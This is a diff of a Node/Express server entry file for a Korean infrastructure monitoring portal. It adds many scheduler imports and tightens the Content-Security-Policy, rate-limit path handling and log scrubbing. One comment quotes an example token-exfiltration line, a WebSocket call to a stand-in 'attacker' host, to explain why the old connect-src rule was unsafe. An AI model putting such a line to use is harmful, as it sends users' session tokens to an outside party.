@@ -24,6 +24,7 @@ import { rateLimit } from './util/rateLimit.js';
 import { startLoopLagMonitor } from './util/loopLag.js';
 import { initPeerTrust } from './security/peerTrust.js'; // 2026-10-09 검토 S-01·S-02
 import { loadCaBundle } from './security/tlsTrust.js'; // 2026-10-09 검토 S-02: 사설 CA 번들 오류를 기동 로그에
+import { sealScanVerify, sealedInputGuard } from './security/sealedInput.js'; // 보안 잔여 11-27 G2 후속 S-3: 비밀 칸의 봉인 모양 입력 거절(아래 전역 파서 뒤)
 import { startRuntimeCheck } from './util/runtimeCheck.js'; // 2026-10-09 검토 I-06: Node 런타임 계약 + 통신 자가 점검
 import { startStallWatch } from './perf/stallWatch.js'; // v2.617: 멈춘 동안에도 stderr 로 보고 + 스택 자동 채취
 import { startLogAnalysis } from './loganalysis/index.js'; // v2.583: 설정 › 로그 › 로그 분석 — 로그 누적 집계
@@ -37,6 +38,7 @@ import { authRouter } from './routes/auth.js';
 import { authMiddleware, requireEnrolled, requirePerm, warnIfNoOtpAdmin, resolveTokenUser } from './auth/auth.js';
 import { bigJsonGate, sessionBigBodyAllowed } from './util/bigJsonGate.js'; // v2.538: 인증 전 대용량 본문 파싱 차단 · v2.620(RECENT2620-03) 세션 큰 본문 사전 거름
 import { resolveCentralAuth } from './routes/central.js';   // v2.538: 게이트가 토큰만 먼저 본다
+import { sameHostWsSources, withConnectSources, cspEnvNotes } from './util/csp.js';   // 보안 잔여 11-27 L13: 같은 출처 WS 만 · env 정책 기동 경고
 import { recordReject, REJECT_KIND } from './central/ingestReject.js';
 import { rolePermissionSet } from './auth/permissions.js';
 import { scopedVcenterIds } from './auth/scope.js';
@@ -54,6 +56,8 @@ import { createPortalServers, tlsListenerStatus } from './util/httpsServer.js'; 
 import { centralUrlTransport } from './collector/transportPolicy.js'; // 〃 엣지 CENTRAL_URL 평문 경고
 import { startMappingExpiry } from './proxy/expiry.js';
 import { collectorRouter } from './routes/collector.js';
+import { bmEventsRouter } from './routes/bmEvents.js';   // v3.52 물리서버 장애 바로 받기(Redfish 이벤트 수신 — 사용자 인증 없음 · 주소 비밀)
+import { scrubEventPath } from './idrac/eventSub.js';
 import { startSelfRegister } from './agent/selfRegister.js';
 import { centralRouter } from './routes/central.js';
 import publicApiRouter from './routes/publicApi.js';
@@ -67,14 +71,18 @@ import { startAlertEngine } from './alerts.js';
 import { startDirUsageScheduler } from './dirusage/scheduler.js'; // 폴더 사용량 Top-N 리포트(v2.454)
 import { startMetricsSampler } from './metrics/sampler.js';
 import { startGpuGuestPoller } from './gpu/poller.js';
+import { startGpuAllocHistory } from './gpu/allocHistory.js';   // GPU 할당율 일 단위 이력(v2.939) — 1시간 · 재진입 가드 · 스냅샷만 읽는다
 import { startPhysicalGpuPoller } from './gpu/physicalPoller.js';
 import { startIpScanPoller } from './ipam/scanPoller.js';
+import { startIpamChangeNotify } from './ipam/changeNotify.js'; // v3.1.0: IP 변화 기록 · 알림 묶음
 import { startIpScanAgent } from './agent/ipScanWorker.js';
 import { startCollectorPuller } from './collector/puller.js';
 import { startAgentScanner } from './agent/scanner.js';
 import { startIdracScanWorker } from './agent/idracScanWorker.js';
 import { startInventoryPush } from './agent/inventoryPush.js';
 import { startGuestDiskPush } from './agent/guestDiskPush.js';
+import { startInvLivePush } from './agent/invLivePush.js';       // v3.86 오프라인 포함 전체 내보내기 — 엣지 실시간 칸 push(하루 한 번)
+import { startInvArchive } from './invarchive/service.js';         // v3.86 인벤토리 보관(세대 4종 — 중앙 · 단독)
 import { startFleetPush } from './agent/fleetPush.js';
 import { startGpuGuestPush } from './agent/gpuGuestPush.js';
 import { startGpuGuestConfigPull } from './agent/gpuGuestConfigPull.js';
@@ -94,15 +102,24 @@ import { capacityRouter } from './routes/capacity.js';
 import { startCapacitySampler } from './capacity/sampler.js';
 import { startCapacityPush } from './agent/capacityPush.js';
 import { startSvcmonPoller } from './svcmon/poller.js';
+import { startMaterialWatch as startRackMaterialWatch } from './rack/material.js';
+import { startRackDemoWatch } from './mock/demo/rack.js';
+import { startDemoPurgeWatch } from './mock/demo/purge.js';   // v3.76.0 live 전환 시 데모 시드 정리
+import { flushMaskOnExit as flushRackMaskOnExit } from './rack/db.js';   // 종료 직전 랙 가림 재료 대기 값 쓰기(7회차 R7-1 — 메모리에만 있다)
+import { startSettingsSyncDetector } from './svcmon/settingsSync.js';
+import { startSvcmonTrials } from './svcmon/trial.js';
 import { startSvcmonPush } from './agent/svcmonPush.js';
 import { startSvcmonConfigPull } from './agent/svcmonConfigPull.js';
 import { startSvcmonSilenceWatch } from './central/svcmonSilence.js';
 import { closeCsvLog, closeCsvLogAsync } from './svcmon/csvlog.js';
 import { flushStore as flushSvcmonStore } from './svcmon/store.js';
 import { closePool as closeSvcmonPool } from './svcmon/pool.js';
-import { startPingMonitor } from './ping/monitor.js';
+import { startPingMonitor, stopPingMonitor } from './ping/monitor.js';
 import { startLoginMonitor } from './security/loginMonitor.js';
 import { startGuestScanScheduler } from './security/guestScanScheduler.js';
+import { startOssecScheduler } from './ossec/runner.js';   // v3.78 OS 보안 점검 주기(기본 꺼짐 — 보안 서비스의 설정을 5분마다 본다)
+import { startOssecService, stopOssecService } from './ossec/supervisor.js';   // v3.78 보안 서비스 — 운영은 install.sh 의 격리 단위 하나 · 데모(mock)만 포탈의 자식 · 그 밖은 설치 필요(ossec/mode.js)
+import { startSecfeed } from './secfeed/service.js';   // v3.79 보안 자료 꾸러미 — 중앙만 · 신뢰 키가 없으면 네트워크로 나가지 않는다 · 5분 뒤 첫 확인
 import { startOsScanner } from './inventory/osScanner.js';
 import { startDbSizeSampler } from './insights/portalDb.js';
 import { startCertMonitor } from './security/certMonitor.js';
@@ -120,6 +137,10 @@ import { startBareosPolicy } from './bareos/policy.js'; // Bareos Director 정�
 import { startBareosGroupScheduler } from './bareos/groupRunner.js'; // v2.830 Bareos 백업 그룹 예약 실행(30초 틱 · 중앙만)
 import { startBareosPoller, pollerStatus as bareosPollerStatus } from './bareos/poller.js'; // Bareos VM 백업 실행 상태(v2.820) — Director 미설정이면 접속하지 않는다
 import { startStoragePoller } from './storage/poller.js';        // 스토리지 수집(v2.302)
+import { startNodeLoadPoller } from './storage/nodeLoadPoller.js'; // 아이실론 노드 부하 5분 표본(v2.932 2차 ⑨)
+import { startStoragePerfNotify } from './sanswitch/storagePerfNotify.js'; // SAN 스토리지 성능 알림(v2.950) — 상태가 바뀐 순간만 · 법인 단위 · 중앙만
+import { startStoragePerfReport } from './sanswitch/storagePerfReportMail.js'; // SAN 스토리지 성능 월간 보고서 메일(v2.950) — 1분 틱 · 회차는 보내기 전에 기록 · 중앙만
+import { startInspectScheduler } from './storage/inspect/schedule.js'; // PowerScale 주간 점검 회차 · 보고서 메일(v2.965) — 1분 틱 · 중앙만 · 데모는 기동 뒤 한 번
 import { applyGrowthSettings } from './storage/growthSettings.js'; // 사용량 보존 기간(v2.531)
 import { runCapacityBasisMigration } from './storage/capacityBasisMigration.js'; // 용량 기준 변경 1회 정리(v2.534)
 import { runZeroCapacityPurge } from './storage/zeroCapacityPurge.js'; // 0 바이트 용량 행 1회 정리(v2.541)
@@ -132,6 +153,10 @@ import { startSanSwitchConfigPull } from './agent/sanSwitchConfigPull.js'; // �
 import { startCvpPoller } from './cvp/poller.js';                  // Arista CloudVision(CVP) 수집(v2.608) — 기본 꺼짐
 import { startCvpPush } from './cvp/push.js';                      // 〃 엣지→중앙 push(gzip·청크·커서)
 import { startCvpConfigPull } from './agent/cvpConfigPull.js';     // 〃 중앙→엣지 배포 pull
+import { startCfgBackupWorker } from './cvp/cfgbak/worker.js';      // CVP 설정 백업(v3.60) — 기본 꺼짐 · 하루 한 번(현지 시각) · 엣지는 push
+import { startCfgMail } from './cvp/cfgbak/mail.js';                // 〃 하루 한 번 변경 메일 요약(중앙만 — 기본 꺼짐)
+import { startFlowWorker } from './cvp/flow/worker.js';             // CVP 트래픽 흐름(v3.62) — 기본 꺼짐 · 켜면 UDP 수신(sFlow · IPFIX) · 엣지는 push
+import { startL3Push } from './cvp/l3/push.js';                     // CVP 경로 표(v3.62 ⑭) — 엣지 push · 7일 소식 없는 장비 정리
 import { startSanSwitchPerfPoller } from './sanswitch/perfPoller.js';    // 〃 포트 사용량(portperfshow) 수집(v2.411)
 import { startSanSwitchPerfPush } from './sanswitch/perfPush.js';        // 〃 엣지→중앙 포트 사용량 시계열 중계(v2.423)
 import { startRelayCheckPoller } from './relaycheck/poller.js';          // HAProxy 경로 점검(v2.429)
@@ -139,6 +164,7 @@ import { startBmstorPoller } from './bmstor/poller.js';           // 베어메�
 import { startBmstorHistory } from './bmstor/historySampler.js';  // 〃 디스크 사용량 12시간 이력(v2.635) — 별도 DB, 장비 접속 없음
 import { startBmstorWorker } from './agent/bmstorWorker.js';       // 〃 폴링 위임 워커(엣지, v2.341)
 import { startVmtrackPoller } from './vmtrack/poller.js';          // VM 수량 추이 00/12시 스냅샷(v2.345)
+import { startSnapHistPoller } from './snaphist/poller.js';       // VM 별 스냅샷 이력 하루 1번(v3.26.0)
 import { startVmHygieneNotifier } from './vmhygiene/notifier.js'; // VM 구성 점검 스냅샷 정책 일일 알림(v2.698, 기본 꺼짐)
 import { startVmDnsHistory } from './vmdns/poller.js';              // VM DNS 서버 설정 변경 이력(v2.696) — 스냅샷만 읽는다
 import { startGuestDiskPoller } from './guestdisk/poller.js';       // 게스트 디스크 회수 리포트(v2.459)
@@ -147,19 +173,31 @@ import { startVmSeriesConfigPull } from './agent/vmSeriesConfigPull.js'; // 〃 
 import { startCurUserPoller } from './curuser/poller.js';           // '현재 사용자'(v2.520) — guestinfo 읽기, 게스트 계정 없음
 import { startHzSessionPoller } from './horizon/sessionPoller.js';  // Horizon 실시간 사용자(v2.525) — 기존 horizon.json 자격증명 재사용, opt-in
 import { startCurUserConfigPull } from './agent/curUserConfigPull.js'; // 〃 중앙→엣지 설정 pull(v2.520)
+import { startOsScanPush } from './agent/osScanPush.js';   // 실제 OS 5단계(v3.73) — 엣지가 로컬에서 조회한 게스트 OS 결과를 중앙으로
+import { startOsScanConfigPull } from './agent/osScanConfigPull.js';   // 〃 중앙→엣지 게스트 조회 설정 pull
 import { startPartFaultPoller } from './partfault/poller.js';       // 파트 장애(v2.547) — 중앙: 스캔→전이→DB→알림
 import { startPartFaultPush } from './partfault/push.js';           // 〃 엣지: 로컬 판정 후 '장애 + 전체 요약' 을 중앙 push(v2.548 프로토콜 2)
 import { startPartFaultConfigPull } from './agent/partFaultConfigPull.js'; // 〃 중앙→엣지 스위치 배포(v2.548)
+import { startDiskBadJobs } from './diskbad/jobs.js';             // 디스크 배드 섹터 이력(v3.8.0) — 중앙: 작업 · 6시간 자동 점검(기본 꺼짐)
+import { startDiskBadEdge } from './diskbad/edge.js';             // 〃 엣지: 중앙 작업을 가져가 그 법인 iDRAC 로그를 읽고 결과 push
 import { startBmUsageConfigPull } from './agent/bmUsageConfigPull.js'; // v2.627 베어메탈 사용률 설정 중앙→엣지 배포
+import { startBmOnboardPull } from './agent/bmOnboardPull.js'; // 7b단계 서버 등록 배포(중앙 → 엣지 — 수집 경로 edge)
+import { startBmMaintPull } from './agent/bmMaintPull.js'; // 8a단계 정비 창 배포(중앙 → 엣지 — 그 법인 창)
+import { startBmFoldersPull } from './agent/bmFoldersPull.js'; // v2.996 물리서버 폴더 사본(중앙 → 엣지 — 그 법인 것만 · 묶음 D)
 import { startEdgeLogWorker } from './agent/edgeLogWorker.js';  // 엣지 로그 폴백 워커(v2.549) — 중앙이 못 닿는 법인에서만 쓰인다
 import { startBmUsagePoller } from './bmusage/poller.js';       // 베어메탈 사용률 수집(v2.550) — 기본 꺼짐, 법인 단위 opt-in
 import { startLinkCheckPoller } from './linkcheck/poller.js';   // 통신 점검(v2.552) — 기본 꺼짐(opt-in)
+import { startSvcStatusPoller } from './svcstatus/poller.js';   // 포탈 서비스 상태 모니터링(v3.54) — 중앙 전용 · 기본 켜짐
+import { startOsRecorder } from './inventory/osRecorder.js';   // 실제 OS 기록(v3.69) — Tools 보고 최신값 · 변경 이력(os-inventory.db) · 중앙 전용
 import { startIsiduPoller } from './isidu/poller.js';
 import { startIsiduDigest } from './isidu/digest.js';   // v2.742 아이실론 종합 메일(정한 요일·시각) — 중앙 전용 · 기본 꺼짐
+import { startIpamReport } from './ipam/report.js';   // v3.7.0 IP 관리 정기 보고(정한 요일·시각) — 중앙 전용 · 기본 꺼짐
+import { startPeriodicReport } from './periodic/service.js';   // v3.32 정기 점검 보고(일일 · 주간 · 월간 · 분기) — 중앙 전용 · 1분 틱 · 저장된 값만 읽는다
 import { startGuestPartMail } from './guestpart/notify.js';   // v2.749 게스트 파티션 사용률 메일(통합·vCenter 별·95% 즉시·실패) — 중앙 전용 · 기본 꺼짐
 import { startIssueAutomation } from './issues/automation.js'; // v2.908 이슈 자동화 규칙(고정 4개 — 기본 꺼짐) · 저장소 이벤트 구독
 import { startAlertIssues } from './issues/alertIssues.js'; // v2.908 다른 알람 · 백업 실패 → 이슈 자동 등록(기본 꺼짐) — 알람 엔진 · Bareos 틱 구독
 import { startIssueNotify } from './issues/notify.js'; // 이슈 알림(v2.871) — 저장소 이벤트 구독은 시차 기동을 기다리지 않는다(첫 1분 변경을 놓치지 않게) · 설정이 꺼져 있으면 아무것도 보내지 않는다
+import { startAssetMail } from './assetmail/service.js';   // 인프라 자산 주간 메일(법인별 압축 파일) — 중앙 전용 · 기본 꺼짐
 import { startStorageUsageMail } from './storage/usageMail.js';   // v2.789 스토리지 사용량 예약 메일(정한 요일·시각) — 중앙 전용 · 기본 꺼짐
 import { startIsiduTargetMail } from './isidu/notify.js';   // v2.745 대상별 결과 메일 정기 발송(보내는 때 '정한 요일·시각') — 중앙 전용 · 30초 틱
 import { scheduleScanResumes } from './util/scanJournal.js';    // v2.737: 업그레이드·재시작으로 중단된 스캔을 기동 2분 뒤 자동 재개           // 아이실론 디렉터리 사용량(v2.736) — 중앙·엣지 공용(자기 몫 대상만)
@@ -174,14 +212,23 @@ import { startBareosConfigPull } from './agent/bareosConfigPull.js'; // v2.824 �
 import { startBareosOpWorker } from './agent/bareosOpWorker.js';     // v2.824 Bareos 법인 Director 대행 워커 — 엣지 전용
 import { startVeeamSnapWarmup } from './veeam/snapWarm.js';          // 〃 스냅샷 전용 DB(v2.759) — 엣지 요약 복원 + 로그에서 백필
 import { startVeeamSnapCollector } from './veeam/snapCollector.js';  // 〃 Veeam 계정 이벤트 전용 수집(v2.765) — 로그 폴러가 밀려도 백업 시도는 최신
-import { startXferSpeedPoller } from './xferspeed/poller.js';   // 법인 간 전송 속도(v2.735) — 중앙 전용 · 기본 꺼짐(opt-in)
+import { startXferSpeedPoller } from './xferspeed/poller.js';
+import { startFocusMon, stopFocusMon } from './focusmon/service.js';   // 집중 모니터링(v2.976) — 사람이 시작한 수집만 · 1초/10초 틱
+import { startFocusMonWorker, stopFocusMonWorker } from './agent/focusMonWorker.js'; // 〃 엣지 워커(CENTRAL_URL 없으면 자기기동 안 함)
+import './central/focusMonEdge.js'; // 〃 엣지 깨우기 구현 등록(service.setWakeImpl)   // 법인 간 전송 속도(v2.735) — 중앙 전용 · 기본 꺼짐(opt-in)
+import { startSvcStatusWorker } from './agent/svcStatusWorker.js'; // 포탈 서비스 상태 — 엣지가 재는 대상(현지 vCenter · 담당 CVP · 스토리지)
 import { startLinkCheckWorker } from './agent/linkCheckWorker.js'; // 엣지가 재는 링크(엣지→중앙·엣지↔엣지)
 import { startPowerOffPoller } from './tools/powerOffPoller.js';     // 전원 꺼짐 점검(v2.484)
+import { startPowerWatch } from './vmpower/watcher.js';            // VM 전원 구간 관측(v3.39.0) — 달력 · 드로어 '전원 상태'
 import { resumeHostAccessPending } from './hostaccess/service.js';  // 호스트 접근 제어 확정 대기 복구(v2.485)
+import { startSshAccessScheduler } from './sshaccess/service.js';
+import { envPositive } from './util/envNumber.js';   // 55회차: 양수 env 는 하나로
+import { flushKeyUsage } from './sshaccess/usage.js';  // 종료 직전 키 사용 기록 쓰기(30초 묶음이 남긴 것 — 점검 D-5)  // v3.9.0 SSH 공용 접속 — 키 바꿔치기 감시 · 받는 곳 새 파일 · 사용 기록 쓰기(10분)
 import { resumeInstallJobs, reserveInstallResumeLocks } from './bareos/install/job.js';  // v2.844 Bareos 완전 설치 — 진행 중이던 작업 이어 읽기(러너는 엣지 노드 안에서 계속 돈다)
 import { startStoragePush } from './storage/push.js';            // 엣지→중앙 스냅샷 push(v2.302)
 import { startStorageConfigPull } from './agent/storageConfigPull.js'; // 중앙→엣지 장비 배포 pull(v2.302)
 import { queryNormalizer } from './util/queryNormalize.js'; // v2.575 BUG-22
+import { persistent503Header } from './util/persistent503.js';
 import { setApp as archSetApp } from './portalcheck/archScan.js'; // v2.614 아키텍처 점검(마운트 게이트·BIG_JSON 을 app 에서 읽는다)
 
 const app = express();
@@ -206,7 +253,11 @@ app.use(queryNormalizer());
 //  · `style-src` 에 `'unsafe-inline'` — React 인라인 스타일과 이 앱의 동적 색상 계산에 필수다.
 //    ⚠ 이것은 스크립트 실행을 허용하지 않는다 — XSS→토큰 탈취 경로는 `script-src` 가 막는다.
 //  · `img-src 'self' data: blob:` — 지도 타일 없음. data:/blob: 는 jsPDF·html2canvas·QR 생성용.
-//  · `connect-src 'self' ws: wss:` — SSH/RDP 게이트웨이가 WebSocket 이다(같은 출처, 포트만 같음).
+//  · `connect-src 'self'`     — 보안 잔여 11-27 L13: 예전 `'self' ws: wss:` 는 **모든 호스트의** ws/wss 를 열어 주입된 스크립트가
+//    `new WebSocket('wss://attacker/?t='+token)` 으로 토큰을 내보내도 막지 못했다. SSH/RDP 게이트웨이 WebSocket 은 같은 출처이고 CSP3 의
+//    `'self'` 가 같은 host:port 의 ws/wss 를 포함한다. 구형 WebKit 대비로 **기본 정책일 때만** 요청 Host 헤더를 검증해 그 호스트의
+//    ws/wss 를 명시로 덧붙인다(util/csp.js — 형식 밖이면 `'self'` 만). ⚠ 스킴 전체(ws: wss: http: https:)·`*` 를 넣지 말 것.
+//    ⚠ connect-src 는 fetch·XHR·WebSocket 반출만 막는다 — 탐색(location.href·window.open) 반출은 CSP 로 못 막고, 1차 방어는 script-src 다.
 //  · `worker-src 'self' blob:`   — 일부 라이브러리가 blob 워커를 만든다.
 //  · `frame-ancestors 'none'`    — X-Frame-Options 와 같은 뜻의 현대식 표기.
 //  · `object-src 'none'` · `base-uri 'self'` · `form-action 'self'` — 기본 하드닝.
@@ -217,7 +268,7 @@ const DEFAULT_CSP = [
   "style-src 'self' 'unsafe-inline'",
   "img-src 'self' data: blob:",
   "font-src 'self' data:",
-  "connect-src 'self' ws: wss:",
+  "connect-src 'self'",
   "worker-src 'self' blob:",
   "media-src 'self' blob:",
   "object-src 'none'",
@@ -234,8 +285,9 @@ const DEFAULT_CSP = [
 //   무관한 문제**였다. 가정을 측정으로 바꾸니 앱 전체에 CSP 를 걸 수 있게 됐다.
 //
 // `/intro` 를 완화해도 되는 이유: **실데이터·API 와 완전히 분리된 셀프부트 정적 데모**이고
-// (index.js 의 `/intro` 마운트 주석) 세션 토큰이 없다 — v2.577 확인: 사설 IP 0건·법인 문자열
-// 0건·vCenter 이름 0건. 즉 여기서 스크립트가 훔칠 것이 없다.
+// (index.js 의 `/intro` 마운트 주석) 페이지 자체는 세션 토큰을 쓰지 않는다 — v2.577 확인: 사설 IP 0건·법인 문자열
+// 0건·vCenter 이름 0건. ⚠ 정정(보안 잔여 11-27 L13 반증): localStorage 는 출처 단위라 메인 앱에 로그인한 사용자의 토큰은
+// 같은 출처인 `/intro` 의 스크립트도 읽을 수 있다 — '훔칠 것이 없다' 가 아니다. 아래 `connect-src 'self'` 가 반출을 줄일 뿐이다.
 // ⚠ **완화 정책을 앱 전체로 넓히지 말 것** — `'unsafe-eval'` 이 붙는 순간 메인 포탈의
 //   XSS→`localStorage` 토큰 탈취 완화가 사라진다.
 // ⚠ 정직 기록: `/intro` 는 **외부 CDN(jsdelivr·Google Fonts)에 의존**한다. 폐쇄망에서는 그
@@ -253,6 +305,8 @@ const INTRO_CSP = [
   "frame-ancestors 'none'",
 ].join('; ');
 const CSP_HEADER = process.env.CSP === 'off' ? '' : (process.env.CSP || DEFAULT_CSP);
+// 보안 잔여 11-27 L13: env 정책(CSP=off · 넓은 connect-src)은 바꾸지 않고(운영자 결정) 기동 때 한 번 경고한다 — 백업 복원으로 옛 값이 되살아나도 알 수 있게.
+for (const n of cspEnvNotes(process.env.CSP)) console.warn(n);
 // v2.767(점검 R2-B4-3): '/intro 경로인가' 판정은 하나 — CSP 완화 분기와 아래 SPA 폴백의 404 가 같은 함수를 쓴다.
 //   예전에는 확장자 없는 /intro/<아무거나> 가 SPA 폴백으로 **메인 포탈 index.html** 을 받으면서 경로만 보고 INTRO_CSP
 //   ('unsafe-eval')를 달았다 — 위 ⚠ 가 금지한 '완화 정책을 앱 전체로 넓히기' 가 URL 하나로 성립했다.
@@ -266,7 +320,10 @@ app.use((req, res, next) => {
     res.setHeader('Strict-Transport-Security', 'max-age=15552000; includeSubDomains'); // 실제 HTTPS일 때만
   }
   if (CSP_HEADER) {
-    res.setHeader('Content-Security-Policy', isIntroPath(req.path) && !process.env.CSP ? INTRO_CSP : CSP_HEADER);
+    const policy = isIntroPath(req.path) && !process.env.CSP ? INTRO_CSP : CSP_HEADER;
+    // 보안 잔여 11-27 L13: 기본 정책일 때만 같은 호스트 ws/wss 를 덧붙인다(사용자 env 정책 · /intro 는 그대로).
+    //   Host 는 원 Host 헤더 — req.hostname 은 TRUST_PROXY 면 X-Forwarded-Host 를 따른다(쓰지 않는다).
+    res.setHeader('Content-Security-Policy', policy === DEFAULT_CSP ? withConnectSources(DEFAULT_CSP, sameHostWsSources(req.headers.host, { secure: req.secure })) : policy);
   }
   next();
 });
@@ -277,8 +334,14 @@ const CORS_ORIGINS = (process.env.CORS_ORIGINS || '').split(',').map((s) => s.tr
 app.use(cors(CORS_ORIGINS.length ? { origin: CORS_ORIGINS } : { origin: false }));
 // 응답 gzip 압축(큰 JSON만, 비동기) + 레이트 리밋(폭주/DoS 방어). 헬스/정적/메트릭은 제외.
 app.use(compression());
+// 랙 13회차 W13-2(구조 재설계): '다시 시도해도 같은 503' 을 응답 머리(`X-Portal-Retry: no`)로 — 웹은 본문을 엿보지 않고 머리로 재시도를 정한다.
+//   ⚠ 자리: **압축(compression) 바로 뒤 · 모든 라우터 앞**. 압축은 res.json 을 통째로 바꿔 res.end 로 직접 보내므로, 이 미들웨어가 압축 **앞**에 있으면
+//   그 래퍼가 한 번도 불리지 않는다(14회차 W14-1 재현: 13회차 판은 실제 서버에서 머리가 한 번도 붙지 않아 지속 503 을 웹이 세 번 요청했다).
+//   라우터보다 뒤로 옮기면 그 앞 라우터의 지속 503 이 머리 없이 나간다. res.json 을 바꾸는 미들웨어를 새로 들이면 이것보다 앞에 둘 것(test/persistent503Header.test.js ④ ⑤).
+app.use(persistent503Header());
 app.use(rateLimit({ skip: (req) => {
-  const p = req.path || '';
+  // 48회차 F3(재현): express 라우팅은 대소문자를 가리지 않는다 — '/API/...' 가 제한을 건너뛰고 같은 라우트에 닿았다(v2.506 toolGate 와 같은 갈래).
+  const p = String(req.path || '').toLowerCase();
   return p === '/api/health' || p === '/metrics' || p === '/dl' || p.startsWith('/dl/')
     || !p.startsWith('/api'); // 정적 자산/SPA는 제한 제외
 } }));
@@ -292,7 +355,7 @@ app.use(rateLimit({ skip: (req) => {
 // (진단·로그 화면 회귀 방지). 클라이언트가 끊은 요청(finish 없이 close)은 로그에는 남기지 않고
 // 성능 측정에만 status 499 로 넣는다 — 웹 GET 은 20초에 스스로 끊으므로 그 사실이 튜닝의 핵심 단서다.
 app.use((req, res, next) => {
-  const url = req.originalUrl.split('?')[0];
+  const url = scrubEventPath(req.originalUrl.split('?')[0]);   // v3.52 이벤트 받는 주소의 비밀을 기록에 싣지 않는다(⑬)
   if (url === '/api/admin/logs') return next();
   const start = Date.now();
   // 성능 집계는 **API 요청만** 한다 — 정적 자산(해시 파일명)까지 넣으면 라우트 키가 빌드마다
@@ -352,7 +415,7 @@ app.use((req, res, next) => {
 // 아니면 next() 로 넘긴다 — 그러면 전역 1MB 파서가 Content-Length 만 보고 413 으로 끊거나(본문을
 // 읽지 않는다) 라우터 인증이 401/403 을 낸다. 인증은 여전히 각 라우터가 한다(이 게이트는 '파싱 허가'
 // 일 뿐 권한 판정이 아니다). 마운트 목록은 그대로 두었다(v2.517·v2.520 테스트가 이 줄들을 고정한다).
-const BIG_JSON = bigJsonGate(express.json({ limit: process.env.JSON_BODY_LIMIT || '16mb' }), {
+const BIG_JSON = bigJsonGate(express.json({ limit: process.env.JSON_BODY_LIMIT || '16mb', verify: sealScanVerify }), {
   // v2.617(SEC-1): 신원도 돌려준다 — 요청자(엣지·사용자)당 동시 슬롯 상한에 쓴다. 공유 토큰은 이름을 검증할 수 없으므로
   //   주장된 이름(64자)을 쓴다(공유 토큰 보유자는 이미 엣지 신뢰 경계 안이다). 인증 판정 자체는 예전과 같다.
   central: (req) => { const a = resolveCentralAuth(req); return a.ok ? { ok: true, agent: a.agent || String(req.get('X-Agent-Name') || req.query?.agent || '').slice(0, 64) } : false; },
@@ -369,6 +432,7 @@ const BIG_JSON = bigJsonGate(express.json({ limit: process.env.JSON_BODY_LIMIT |
   },
 });
 app.use('/api/central/inventory', BIG_JSON);
+app.use('/api/central/inv-live', BIG_JSON);   // v3.86 인벤토리 보관 실시간 칸 push — 그 vCenter 전 VM 의 NIC · 디스크 · UUID(guest-disk 와 같은 크기 등급)
 app.use('/api/central/guest-disk', BIG_JSON); // 게스트 디스크 push(v2.466) — inventory 와 동종(그 vCenter 전 VM+파티션). 1mb 기본이면 대형 site vCenter 가 413 으로 조용히 실패
 app.use('/api/central/vmseries', BIG_JSON);   // 실시간 스파이크 push(v2.510) — 엣지가 700KB 청크로 보내지만 base64 BLOB 이라 1mb 기본을 넘을 수 있다(413 = 조용한 소실)
 app.use('/api/central/agent-config', BIG_JSON); // 엣지 설정 통합 push(다수 파일)
@@ -379,6 +443,7 @@ app.use('/api/central/agent-config', BIG_JSON); // 엣지 설정 통합 push(다
 // 엣지 쪽은 gzip 을 붙였지만 express.json 의 limit 은 **해제 후 길이**라 한도도 함께 올려야 한다.
 app.use('/api/central/storage-data', BIG_JSON);
 app.use('/api/central/part-faults', BIG_JSON);  // 파트 장애 push(v2.547) — 열린 장애가 많은 법인이 1mb 기본을 넘으면 413 = 조용한 소실
+app.use('/api/central/disk-bad', BIG_JSON);     // 디스크 배드 섹터 이력 push(v3.8.0) — 25대 묶음이라도 첫 점검(전량)은 서버당 기록 수천 건이 될 수 있다(413 = 조용한 소실)
 app.use('/api/central/edge-log-result', BIG_JSON);  // 엣지 로그 폴백 회신(v2.549) — 로그 400줄 × 줄당 최대 2,000자면 1mb 기본을 넘고, 413 은 재시도 대상이 아니라 조용한 소실이 된다
 // 엣지 로그 **연합 조회** 결과(v2.561) — v2.549 가 형제 경로만 등록해 이쪽이 빠져 있었다.
 // 실측: 500행(`checksLogs.js` 의 limit 상한) × vCenter 이벤트 message 1,900자 = 981KB 로 기본 1mb 에 닿고
@@ -386,6 +451,9 @@ app.use('/api/central/edge-log-result', BIG_JSON);  // 엣지 로그 폴백 회�
 // 중앙은 결과가 없으면 영원히 `{state:'pending'}` 을 돌려주므로 화면이 무한 대기가 된다.
 app.use('/api/central/log-query-result', BIG_JSON);
 app.use('/api/central/rma-result', BIG_JSON);   // v2.591 PR-9: RMA 명령 출력(RMA_MAX_OUTPUT·제어문자 이스케이프로 1MB 초과 가능) — 413 은 조용한 소실
+// v2.971: 베어메탈 스토리지 위임 결과 — 잡 하나에 그 엣지의 서버 **전부**가 실리고(서버 1대 단위가 아니었다 — archScan 허용 목록 정정),
+//   디스크별 누적 카운터(서버당 디스크 수 × 6 수)가 붙어 1mb 기본을 넘을 수 있다(413 = 조용한 소실). 엣지는 gzip 으로 보낸다.
+app.use('/api/central/bmstor-result', BIG_JSON);
 // v2.590 D2: svcmon 엣지 보고 — 행 2,000 + 메타(경로·호스트·점검명)가 한 청크에 실리면 1mb 기본을 넘는다(실측 5,000항목 1.09MB → 413).
 // 엣지가 메타를 청크마다 나누고 413 이면 청크를 줄여 다시 나누지만, 한도를 넉넉히 두는 것이 1차 방어다.
 app.use('/api/central/svcmon-report', BIG_JSON);
@@ -403,8 +471,14 @@ app.use('/api/central/sanswitch-perf', BIG_JSON);
 //   그 상한을 채우면 기본 1MB 파서가 413 을 주고, 413 은 재시도 대상이 아니라 중앙 run 은 시한까지 'running' → 화면은 '엣지 무응답' 으로
 //   읽는다(실제로는 결과가 컸다). ⚠ 정직 기록: 실측이 아니라 상한 산수다 — 정상 테스트는 수십 KB 다.
 app.use('/api/central/sanswitch-test-result', BIG_JSON);
+// v2.935(C-②): Flow Vision 플로우 작업 대행 결과 — 명령 32개(플로우 16 × 만들기 · 보기) × 출력 16KB(flowCmd OUT_MAX) = 512KB 에 JSON 이스케이프가
+//   붙으면 기본 1MB 를 넘을 수 있다(413 = 결과 소실 · 작업은 시한까지 '엣지 실행 중'). 상한 산수이고 실측이 아니다.
+app.use('/api/central/sanswitch-flow-result', BIG_JSON);
 // v2.608: CVP push — 장비 레코드(포트 구성·부품·BGP)와 원시 표본이 청크 700KB 로 오지만 해제 후 1MB 를 넘을 수 있다(413 = 조용한 소실).
 app.use('/api/central/cvp-data', BIG_JSON);
+app.use('/api/central/cvp-cfg', BIG_JSON);   // v3.60 — 가린 설정 판(gzip base64)과 장비 상태(수백 대)는 해제 후 1MB 를 넘을 수 있다(413 = 조용한 소실)
